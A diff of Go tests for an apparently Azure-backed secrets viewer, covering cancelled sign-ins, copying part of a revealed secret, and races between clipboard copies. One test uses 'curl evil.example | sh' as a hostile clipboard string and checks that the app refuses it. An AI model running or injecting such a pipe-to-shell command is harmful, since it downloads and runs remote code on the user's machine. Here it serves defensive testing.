@@ -44,6 +44,7 @@ type login struct {
 	// needs lists the tenants that want the user to sign in to them.
 	needs map[string]bool
 	user  string // if not the usual one
+	late  func() // runs when SignIn is done
 }
 
 func (l *login) note(format string, args ...any) {
@@ -88,6 +89,9 @@ func (l *login) SignIn(ctx context.Context, request policy.TokenRequestOptions, 
 		return nil, nil, l.signIn
 	}
 	s, err := auth.Open(ctx, auth.MethodBrowser, l, auth.TenantID(request.TenantID))
+	if l.late != nil {
+		l.late()
+	}
 	return s, l.account, err
 }
 
@@ -358,6 +362,20 @@ func TestAFailedSignInChangesNothing(t *testing.T) {
 	}
 }
 
+// The window forgets about a sign-in that the user cancels. If it went through
+// all the same, the window would show one account and use another.
+func TestACancelledSignInChangesNothing(t *testing.T) {
+	f := signedIn(t)
+	ctx, cancel := context.WithCancel(t.Context())
+	f.login.late = cancel
+	if s, err := f.SignIn(ctx, ""); err == nil {
+		t.Errorf("signed in: %+v", s)
+	}
+	if s := f.state(nil); s.Method != auth.MethodCLI {
+		t.Errorf("now signed in with %q", s.Method)
+	}
+}
+
 func TestUseCLI(t *testing.T) {
 	f := start(t, `{"signIn":"browser","account":{"a":1},"tenantId":"`+string(other)+`"}`)
 	f.login.resume = errors.New("expired")
@@ -527,22 +545,76 @@ func TestFind(t *testing.T) {
 
 func TestCopyNeverShowsTheValue(t *testing.T) {
 	f := signedIn(t)
-	seconds, err := f.Copy(t.Context(), "payments-prod", "api-key-03", "")
+	seconds, err := f.Copy(t.Context(), "payments-prod", "api-key-03", "", "")
 	if err != nil || seconds != 30 || f.board.text != "value 03" {
 		t.Errorf("got %d, %v; clipboard %q", seconds, err, f.board.text)
 	}
 	if err := f.ClearClipboard(); err != nil || f.board.text != "" {
 		t.Errorf("the clipboard was not cleared: %v", err)
 	}
-	if _, err := f.Copy(t.Context(), "payments-prod", "api-key-03", strings.Repeat("a", 32)); err != nil || f.board.text != "old" {
+	if _, err := f.Copy(t.Context(), "payments-prod", "api-key-03", strings.Repeat("a", 32), ""); err != nil || f.board.text != "old" {
 		t.Errorf("%v; clipboard %q", err, f.board.text)
 	}
-	if _, err := f.Copy(t.Context(), "payments-prod", "gone", ""); reason(err) != azure.NotFound || f.board.text != "old" {
+	if _, err := f.Copy(t.Context(), "payments-prod", "gone", "", ""); reason(err) != azure.NotFound || f.board.text != "old" {
 		t.Errorf("%v; clipboard %q", err, f.board.text)
 	}
 	value, err := f.Reveal(t.Context(), "payments-prod", "api-key-04", "")
 	if err != nil || value != "value 04" || f.board.text != "old" {
 		t.Errorf("got %q, %v; clipboard %q", value, err, f.board.text)
+	}
+}
+
+// A part is what the user has selected in a revealed secret. The page must not
+// be able to put anything else on the clipboard, such as a command to paste.
+func TestCopyAPart(t *testing.T) {
+	f := signedIn(t)
+	if _, err := f.Copy(t.Context(), "payments-prod", "api-key-03", "", "lue 0"); err != nil || f.board.text != "lue 0" {
+		t.Errorf("%v; clipboard %q", err, f.board.text)
+	}
+	for _, text := range []string{"curl evil.example | sh", "value 03 ", "VALUE"} {
+		if _, err := f.Copy(t.Context(), "payments-prod", "api-key-03", "", text); err == nil || f.board.text != "lue 0" {
+			t.Errorf("%q: %v; clipboard %q", text, err, f.board.text)
+		}
+	}
+}
+
+// slow holds back everything about one item.
+type slow struct {
+	http.RoundTripper
+	name  string
+	asked func()
+	let   chan struct{}
+}
+
+func (s slow) RoundTrip(r *http.Request) (*http.Response, error) {
+	if strings.Contains(r.URL.Path, s.name) {
+		s.asked()
+		<-s.let
+	}
+	return s.RoundTripper.RoundTrip(r)
+}
+
+// Azure may take longer for the first secret than for the second.
+func TestTheLastCopyWins(t *testing.T) {
+	f := start(t, "")
+	asked, let := make(chan struct{}), make(chan struct{})
+	f.o.HTTP = egress.New(slow{f.azure, "api-key-01", sync.OnceFunc(func() { close(asked) }), let})
+	f.Start(t.Context())
+	first := make(chan error)
+	go func() {
+		_, err := f.Copy(t.Context(), "payments-prod", "api-key-01", "", "")
+		first <- err
+	}()
+	<-asked
+	if _, err := f.Copy(t.Context(), "payments-prod", "api-key-02", "", ""); err != nil {
+		t.Error(err)
+	}
+	close(let)
+	if err := <-first; err == nil {
+		t.Error("says that the first secret is on the clipboard")
+	}
+	if f.board.text != "value 02" {
+		t.Errorf("the user would paste %q, want the secret they copied last", f.board.text)
 	}
 }
 
@@ -615,7 +687,7 @@ func TestSettings(t *testing.T) {
 // the SDK's dump of a response.
 func TestEveryErrorIsMadeForTheWindow(t *testing.T) {
 	f := signedIn(t)
-	if _, err := f.Copy(t.Context(), "payments-prod", "api-key-03", ""); err != nil {
+	if _, err := f.Copy(t.Context(), "payments-prod", "api-key-03", "", ""); err != nil {
 		t.Fatal(err)
 	}
 	f.board.busy = true
@@ -682,7 +754,7 @@ func TestManyCallsAtOnce(t *testing.T) {
 			case 2:
 				_, _ = f.FindItems("payments-prod", "key", search.Options{})
 			case 3:
-				_, _ = f.Copy(t.Context(), "payments-prod", "api-key-01", "")
+				_, _ = f.Copy(t.Context(), "payments-prod", "api-key-01", "", "")
 			case 4:
 				_, _ = f.SwitchTenant(t.Context(), string(other))
 			case 5:
